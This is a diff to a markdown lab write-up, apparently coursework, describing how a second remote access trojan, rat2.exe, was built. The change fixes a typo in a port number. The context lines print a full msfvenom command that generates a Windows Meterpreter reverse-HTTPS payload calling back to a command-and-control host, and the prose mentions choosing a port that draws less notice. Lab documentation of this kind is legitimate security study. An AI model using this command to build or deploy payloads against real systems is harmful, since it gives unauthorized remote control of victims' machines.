@@ -66,7 +66,7 @@ This screenshot shows `rat2.exe` being created with the following command:
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -f exe -o rat2.exe
 ```
 
-The second RAT used the same payload and C2 address but used port `12002` to provide a second independently configured RAT as required by the assignment. `120021 was used, because the assignment required the payload to use a port of at least 12000, avoiding any possible port conflicts and bypassing some restrictions of attempting to use a lower port which might be picked up on by the system over security reasons. 
+The second RAT used the same payload and C2 address but used port `12002` to provide a second independently configured RAT as required by the assignment. `12002` was used, because the assignment required the payload to use a port of at least 12000, avoiding any possible port conflicts and bypassing some restrictions of attempting to use a lower port which might be picked up on by the system over security reasons. 
 
 
 ## Setting Up the Listener
